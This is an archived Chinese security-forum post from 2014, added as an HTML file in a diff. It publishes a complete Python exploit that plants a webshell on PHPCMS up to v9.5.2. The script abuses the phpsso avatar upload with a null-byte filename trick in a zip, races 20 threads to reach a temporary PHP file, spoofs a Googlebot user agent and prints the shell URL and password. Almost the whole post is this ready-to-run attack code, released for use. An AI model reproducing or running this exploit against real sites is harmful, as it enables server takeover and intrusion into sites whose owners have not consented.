@@ -1,0 +1,277 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>T00ls春节献礼之二：PHPCMS最新Getshell代码Exp,通杀&lt;=v9.5.2所有版本</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>T00ls春节献礼之二：PHPCMS最新Getshell代码Exp,通杀&lt;=v9.5.2所有版本</h1>
+
+<div class="meta">
+
+作者：felixk3y
+
+<br>
+
+发布时间：2014-02-07 14:07:17
+
+<br>
+
+浏览：11737
+
+&nbsp;&nbsp;
+
+评论：43
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">T00ls春节献礼之二：PHPCMS最新Getshell代码Exp,通杀&lt;=v9.5.2所有版本</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-02-07 14:07:17</span>
+<span class="meta_comments"><a href="articles-25658.html#comments">43</a></span>
+                        <span class="meta_author"><a href="members-profile-6343.html" title="felixk3y" rel="author" class="article-meta-data"><i class="fa fa-user"></i>felixk3y</a></span>
+                        <span class="meta_eyes">11737</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">PHPCMS最新的Getshell，通杀Version&lt;=v9.5.2所有版本<br>
+废话不多说,直接放出Exploit：<div id="code0"><pre><code class="py">#coding=GB2312<br>
+#Date: 2014-01-11 23:50<br>
+#Created by felixk3y<br>
+#Name: PHPCMS &lt;=V9.5.2 Arbitrary File Upload Exploit...<br>
+#Blog: [url]http://weibo.com/rootsafe[/url]<br>
+<br>
+import os<br>
+import sys<br>
+import socket<br>
+import urllib<br>
+import urllib2<br>
+import threading<br>
+import msvcrt<br>
+<br>
+# postu: 文件上传post的URL<br>
+# shell: 最终生成shell的URL<br>
+# tmpfile: 文件上传生成的临时文件URL<br>
+# dvalue: 上传头像的data参数值<br>
+# postu &amp; shell &amp; tmpfile &amp; dvalue 这四个参数根据具体情况更改<br>
+# 如果用的是默认的phpcms.zip包,则只需要修改tmpfile &amp; dvalue<br>
+postu&nbsp; &nbsp;= '/phpsso_server/index.php'<br>
+shell&nbsp; &nbsp;= '/phpsso_server/uploadfile/shell.php'<br>
+tmpfile = '/phpsso_server/uploadfile/avatar/1/1/1/1.php'<br>
+dvalue&nbsp;&nbsp;= '3f84AABWUlIDVAFSUwRTVA9QVwRRUAFXAFcLUFNMWgYKAENAQzkDF0cMbgkGTlsAXQdlJQIJCEVqAE5mMUhUJ28FJHV8ABcgXCN5NS5ZNQ'<br>
+<br>
+class upload(threading.Thread):<br>
+&nbsp; &nbsp; def __init__(self,num,loop,host,header,tmpfile,shell):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;threading.Thread.__init__(self)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.num&nbsp; &nbsp;&nbsp;&nbsp;= num<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.loop&nbsp; &nbsp; = loop<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.host&nbsp; &nbsp; = host<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.header&nbsp;&nbsp;= header<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.shell&nbsp; &nbsp;= '%s%s' % (host,shell)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;self.tmpfile = '%s%s' % (host,tmpfile)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; def run(self):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while True:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;print '正在进行第%d轮尝试...\n' % self.loop<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;while(self.num&lt;3):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print '正在进行第%d次尝试访问临时文件...' % self.num<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self._get(self.tmpfile)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self.num += 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self.num = 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;while(self.num&lt;11):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print '正在进行第%d次提交ZIP数据包同时试访问临时文件...' % self.num<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self.send_socket(self.host,self.header)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self._get(self.tmpfile)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self.num += 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self.num = 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;while(self.num&lt;11):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print '正在进行第%d次尝试访问临时文件...' % self.num<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self._get(self.tmpfile)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; self.num += 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self.loop += 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self.num = 1<br>
+<br>
+&nbsp; &nbsp; def _get(self,tmpfile):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;try:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;response = urllib2.urlopen(tmpfile)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if response.getcode() == 200:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print '\nSuccess!\nShell: %s\nPass is [1@3].' % self.shell<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; #os._exit(1)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;except urllib2.HTTPError,e:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;pass<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp; def send_socket(self,host,headers):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if 'http://' in host:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;host = host.split('/')[2]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock.connect((host, 80))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock.send(headers)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock.close()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+<br>
+class ThreadStop(threading.Thread):<br>
+&nbsp; &nbsp; def run(self):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;try:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;chr = msvcrt.getch()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if chr == 'q':<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print "stopped by your action( q )."<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; os._exit(1)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;except:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;os._exit(1)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+def usage():<br>
+&nbsp; &nbsp; print '\n\tUsage: upload-exp.py &lt;url&gt; &lt;cookie&gt;&nbsp; &nbsp; '<br>
+&nbsp; &nbsp; print '\n\tExp: upload-exp.py [url]www.vulns.org[/url] cookie'<br>
+&nbsp; &nbsp; os._exit(0)<br>
+<br>
+def hex_to_asc(ch):<br>
+&nbsp; &nbsp; ch = int(float.fromhex(ch))<br>
+&nbsp; &nbsp; return '{:c}'.format(ch)<br>
+<br>
+def post_data():<br>
+&nbsp; &nbsp; postdata = ''<br>
+&nbsp; &nbsp; asc = hex_to_asc('00')<br>
+&nbsp; &nbsp; repstr = 'php%sphp' % asc<br>
+&nbsp; &nbsp; fps = open('phpcms.zip','rb')<br>
+&nbsp; &nbsp; for sbin in fps.readlines():<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;postdata += sbin<br>
+&nbsp; &nbsp; postdata = postdata.replace('php.php',repstr)<br>
+&nbsp; &nbsp; return postdata<br>
+<br>
+def exploit():<br>
+&nbsp; &nbsp; num&nbsp; &nbsp;&nbsp;&nbsp;= 1<br>
+&nbsp; &nbsp; loop&nbsp; &nbsp; = 1<br>
+&nbsp; &nbsp; threads = []<br>
+&nbsp; &nbsp; host&nbsp; &nbsp;= sys.argv[1]<br>
+&nbsp; &nbsp; cookie = sys.argv[2]<br>
+&nbsp; &nbsp; if 'http://' not in host:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;host = 'http://%s' % host<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; postdata = post_data()<br>
+&nbsp; &nbsp; mhost = host.split('/')[2]<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; params&nbsp;&nbsp;= 'm=phpsso&amp;c=index&amp;a=uploadavatar&amp;auth_data=v=1&amp;appid=1&amp;data=%s' % dvalue<br>
+&nbsp; &nbsp; posturl = '%s?%s' % (postu,params)<br>
+&nbsp; &nbsp; header&nbsp;&nbsp;= 'POST %s HTTP/1.1\r\n' % posturl<br>
+&nbsp; &nbsp; header += 'Host: %s\r\n' % mhost<br>
+&nbsp; &nbsp; header += 'User-Agent: Googlebot/2.1 (+[url]http://www.google.com/bot.html[/url])\r\n'<br>
+&nbsp; &nbsp; header += 'Content-Type: application/octet-stream\r\n'<br>
+&nbsp; &nbsp; header += 'Accept-Encoding: gzip,deflate,sdch\r\n'<br>
+&nbsp; &nbsp; header += 'Content-Length: %d\r\n' % len(postdata)<br>
+&nbsp; &nbsp; header += 'Cookie: %s\r\n\r\n' % cookie<br>
+&nbsp; &nbsp; header += '%s\r\n' % postdata<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; shouhu = ThreadStop()<br>
+&nbsp; &nbsp; shouhu.setDaemon(True)<br>
+&nbsp; &nbsp; shouhu.start()<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; for i in range(20):#线程数不要太小了<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;t = upload(num,loop,host,header,tmpfile,shell)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;t.start()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;threads.append(t)<br>
+&nbsp; &nbsp; for th in threads:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;t.join()<br>
+<br>
+if __name__ == "__main__":<br>
+&nbsp; &nbsp; if len(sys.argv) &lt; 2:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;usage()<br>
+&nbsp; &nbsp; exploit()</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1402/14020714036b84b19304addf1d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1402/14020714036b84b19304addf1d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1402/1402071403ffd5f3e69689b5ef.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1402/1402071403ffd5f3e69689b5ef.jpg" class="size-full visible animated" width="480px"></a></div><br>
+exp打包附带所需的zip包</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6343.html"><span>felixk3y</span></a><span class="posts">8篇文章</span><span class="posts">142篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/rootsafe" target="_blank"></a><li><a href="http://weibo.com/rootsafe" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/rootsafe" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
